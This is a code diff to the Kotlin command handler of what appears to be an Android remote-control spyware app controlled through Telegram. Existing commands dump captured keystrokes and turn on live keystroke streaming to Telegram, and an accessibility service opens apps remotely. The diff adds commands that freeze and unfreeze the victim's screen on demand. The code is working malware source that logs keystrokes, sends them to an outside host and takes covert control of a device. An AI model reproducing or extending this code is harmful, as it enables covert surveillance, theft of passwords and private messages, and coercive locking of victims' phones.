@@ -1,5 +1,5 @@
 // android/app/src/main/java/com/hukumdar/app/KomutYardimci.kt
-// Tam dosya. /at, /uygulamaya_gir, /klavye_ac, /klavye_kapat eklendi.
+// Tam dosya. /ekranı_kilitle ve /ekranı_aç eklendi.
 
 package com.hukumdar.app
 
@@ -44,7 +44,7 @@ object KomutYardimci {
 
             ana == "/klavye" -> {
                 ioPool.execute {
-                    val metin = BildirimYakalayici.klavyeMetni(0) // 0 = tümü
+                    val metin = BildirimYakalayici.klavyeMetni(0)
                     if (metin == "⌨️ Klavye kaydı yok.") {
                         TelegramNet.sendMessage("⌨️ Klavye kaydı yok.\n${klavyeTanilama()}")
                     } else if (metin.length > 4000) {
@@ -65,7 +65,7 @@ object KomutYardimci {
             ana == "/klavye_ac" -> {
                 ioPool.execute {
                     BildirimYakalayici.klavyeAcik = true
-                    TelegramNet.sendMessage("⌨️ Klavye anlık push AÇIK. Her yeni tuş kaydı (1 sn throttle) Telegram'a gönderilecek.")
+                    TelegramNet.sendMessage("⌨️ Klavye anlık push AÇIK (500ms throttle).")
                 }
                 true
             }
@@ -133,6 +133,22 @@ object KomutYardimci {
                 ioPool.execute {
                     val sonuc = ErisimServisi.uygulamaAc(ctx, arg)
                     TelegramNet.sendMessage(sonuc)
+                }
+                true
+            }
+
+            ana == "/ekranı_kilitle" || ana == "/ekrani_kilitle" || ana == "/ekran_kilitle" -> {
+                ioPool.execute {
+                    ErisimServisi.instance?.ekranKilitle()
+                    TelegramNet.sendMessage("🔒 Ekran donduruldu. Açmak için /ekranı_aç yaz.")
+                }
+                true
+            }
+
+            ana == "/ekranı_aç" || ana == "/ekrani_ac" || ana == "/ekran_ac" -> {
+                ioPool.execute {
+                    ErisimServisi.instance?.ekranAc()
+                    TelegramNet.sendMessage("🔓 Ekran kilidi açıldı.")
                 }
                 true
             }
